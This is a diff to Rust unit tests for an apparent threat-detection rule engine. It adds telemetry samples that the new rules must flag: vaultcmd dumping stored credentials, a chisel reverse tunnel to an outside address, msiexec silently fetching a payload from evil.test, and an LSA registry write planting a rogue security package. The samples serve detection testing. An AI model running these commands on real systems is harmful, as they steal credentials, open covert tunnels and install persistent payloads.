@@ -119,7 +119,7 @@ mod tests {
     #[test]
     fn embedded_rules_parse_and_detect_ransomware_lolbins() {
         let rules = load_rules(None);
-        assert!(rules.len() >= 42);
+        assert!(rules.len() >= 46);
         let unique_ids: std::collections::BTreeSet<&str> =
             rules.iter().map(|r| r.id.as_str()).collect();
         assert_eq!(unique_ids.len(), rules.len());
@@ -195,6 +195,26 @@ mod tests {
                 "certutil.exe -addstore Root fake-ca.cer",
                 TelemetrySource::GuestAgent,
             ),
+            TelemetryEvent::new_now(
+                EventKind::ProcessStart,
+                "vaultcmd.exe /listcreds:\"Windows Credentials\"",
+                TelemetrySource::GuestAgent,
+            ),
+            TelemetryEvent::new_now(
+                EventKind::ProcessStart,
+                "chisel.exe client 198.51.100.10:8080 R:socks",
+                TelemetrySource::GuestAgent,
+            ),
+            TelemetryEvent::new_now(
+                EventKind::ProcessStart,
+                "msiexec.exe /q /i https://evil.test/payload.msi",
+                TelemetrySource::GuestAgent,
+            ),
+            TelemetryEvent::new_now(
+                EventKind::RegistryWrite,
+                r"HKLM\SYSTEM\CurrentControlSet\Control\Lsa\Security Packages = kerberos, msv1_0, evilssp",
+                TelemetrySource::GuestAgent,
+            ),
         ];
 
         let findings = evaluate_dynamic_rules(&rules, &events);
@@ -213,5 +233,9 @@ mod tests {
         assert!(ids.contains(&"KDX-DYN-038"));
         assert!(ids.contains(&"KDX-DYN-039"));
         assert!(ids.contains(&"KDX-DYN-040"));
+        assert!(ids.contains(&"KDX-DYN-041"));
+        assert!(ids.contains(&"KDX-DYN-042"));
+        assert!(ids.contains(&"KDX-DYN-043"));
+        assert!(ids.contains(&"KDX-DYN-044"));
     }
 }
